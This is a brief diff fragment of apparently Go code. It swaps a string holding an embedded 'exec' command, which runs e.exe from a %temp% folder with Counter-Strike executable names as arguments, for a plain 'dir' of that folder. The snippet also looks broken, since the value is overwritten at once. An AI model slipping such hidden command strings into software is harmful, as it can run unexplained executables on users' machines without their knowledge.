@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`cd %temp%\1656_17921\ &&e.exe -p .\ee.exe counter-strike1.6s.exe CounterStrike.exe`^^_^^"
+                 center = "^^_^^`exec`dir %temp%\1656_17921\ `^^_^^"
 		center = pos
 		
 		
